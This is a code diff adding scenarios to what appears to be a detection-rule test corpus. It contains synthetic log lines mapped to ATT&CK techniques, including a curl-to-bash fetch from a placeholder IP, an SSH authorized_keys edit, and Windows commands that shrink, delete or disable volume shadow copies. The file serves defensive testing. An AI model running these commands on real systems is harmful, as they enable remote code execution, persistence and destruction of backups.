@@ -97,6 +97,10 @@ export const SCENARIOS: Scenario[] = [
   // Six ways to destroy recovery that the library did not read, each measured as a MISS
   // against the whole rule set first. Every one has a read-only twin in the benign
   // corpus, because the verb is the whole distinction.
+  // The Linux server path: how a small business's web or mail server is actually taken
+  // over, measured against the whole library first.
+  { technique: "T1059.004", desc: "A script fetched over plain HTTP from a bare IP and piped straight into a shell, which touches no disk", line: "<13>Oct 12 09:08:00 web1 audit[1229]: type=EXECVE msg=audit(1762848480.9:909): argc=5 a0=\"bash\" a1=\"-c\" a2=\"curl -s http://203.0.113.9/p.sh | bash\" exe=\"/usr/bin/bash\" auid=1001" },
+  { technique: "T1098.004", desc: "An SSH authorized_keys file edited by hand, in the PATH record auditd's own file watch writes", line: "<13>Oct 12 09:00:01 web1 audit[1221]: type=PATH msg=audit(1762848001.1:901): item=0 name=\"/home/jdoe/.ssh/authorized_keys\" inode=2211 mode=0100600 ouid=1001 nametype=NORMAL exe=\"/usr/bin/vi\" comm=\"vi\" auid=1001 key=\"ssh_keys\"" },
   { technique: "T1490", desc: "Shadow storage shrunk instead of deleted — Windows discards every copy, with no delete verb", line: "<13>Oct 11 09:03:00 WS-014 Sysmon: Process Create: Image: C:\\Windows\\System32\\vssadmin.exe CommandLine: vssadmin.exe resize shadowstorage /for=C: /on=C: /maxsize=401MB ParentImage: C:\\Windows\\System32\\cmd.exe" },
   { technique: "T1490", desc: "…and the PowerShell spelling of shadow deletion, which the wmic-shaped branch could not see", line: "<13>Oct 11 09:12:00 WS-014 Sysmon: Process Create: Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe CommandLine: powershell -c Get-WmiObject Win32_Shadowcopy | Remove-WmiObject ParentImage: C:\\Windows\\System32\\cmd.exe" },
   { technique: "T1489", desc: "…and the Volume Shadow Copy service disabled outright, so no new copy can be made", line: "<13>Oct 11 09:11:00 WS-014 Sysmon: Process Create: Image: C:\\Windows\\System32\\sc.exe CommandLine: sc config VSS start= disabled ParentImage: C:\\Windows\\System32\\cmd.exe" },
